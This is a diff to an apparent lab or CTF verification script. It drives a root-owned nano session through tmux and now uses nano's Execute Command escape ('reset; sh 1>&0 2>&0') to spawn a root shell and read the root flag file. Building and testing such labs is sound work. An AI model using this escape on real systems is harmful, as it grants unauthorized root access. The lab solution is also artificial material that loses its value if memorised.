@@ -153,6 +153,7 @@ try:
     require("__RESET_ROOT_NANO__" in child.before, "tmux nano process is not running as UID 0")
     child.expect(prompt)
 
+    # Nano GTFO: Ctrl+R opens Read File; Ctrl+X switches to Execute Command.
     child.sendline("tmux send-keys -t sadm_session C-r")
     child.expect(prompt, timeout=12)
     file_prompt = False
@@ -166,18 +167,65 @@ try:
         time.sleep(0.2)
     require(file_prompt, "root nano did not open the Read File prompt")
 
-    child.sendline("tmux send-keys -t sadm_session /root/root_279e22f8.txt C-m")
+    child.sendline("tmux send-keys -t sadm_session C-x")
     child.expect(prompt, timeout=12)
-    root_visible = False
-    for _ in range(30):
+    command_prompt = False
+    for _ in range(20):
         child.sendline("tmux capture-pane -p -t sadm_session")
         child.expect(prompt, timeout=12)
         pane = child.before
-        if FLAGS["root"] in pane:
-            root_visible = True
+        if "Command to execute:" in pane:
+            command_prompt = True
             break
         time.sleep(0.2)
-    require(root_visible, "root nano could not read the Root Flag file")
+    require(command_prompt, "Ctrl+R followed by Ctrl+X did not open Nano's Execute Command prompt")
+
+    # Keep the original Nano escape command: it must create a shell inside
+    # the root-owned tmux pane, not merely read a protected file in Nano.
+    child.sendline(
+        "tmux send-keys -t sadm_session "
+        + shlex.quote("reset; sh 1>&0 2>&0")
+        + " C-m"
+    )
+    child.expect(prompt, timeout=12)
+    time.sleep(0.8)
+
+    child.sendline("tmux display-message -p -t sadm_session '#{pane_current_command}'")
+    child.expect(prompt, timeout=12)
+    shell_command = child.before
+    require(
+        re.search(r"\b(sh|dash|bash)\b", shell_command) is not None,
+        f"Nano command execution did not leave an interactive shell in the tmux pane: {shell_command[-500:]!r}"
+    )
+
+    root_probe = (
+        "printf '__RESET_ROOT_UID__'; id -u; "
+        "printf '__RESET_ROOT_FLAG__'; cat /root/root_279e22f8.txt; "
+        "printf '__RESET_ROOT_E2E_END__'"
+    )
+    child.sendline(
+        "tmux send-keys -t sadm_session "
+        + shlex.quote(root_probe)
+        + " C-m"
+    )
+    child.expect(prompt, timeout=12)
+
+    root_verified = False
+    for _ in range(30):
+        child.sendline("tmux capture-pane -p -S -1000 -t sadm_session")
+        child.expect(prompt, timeout=12)
+        pane = child.before
+        if "__RESET_ROOT_E2E_END__" in pane:
+            root_verified = (
+                "__RESET_ROOT_UID__0" in pane
+                and FLAGS["root"] in pane
+            )
+            break
+        time.sleep(0.2)
+    require(
+        root_verified,
+        "interactive Nano shell did not return UID 0 and the exact Root Flag"
+    )
 
 finally:
     try:
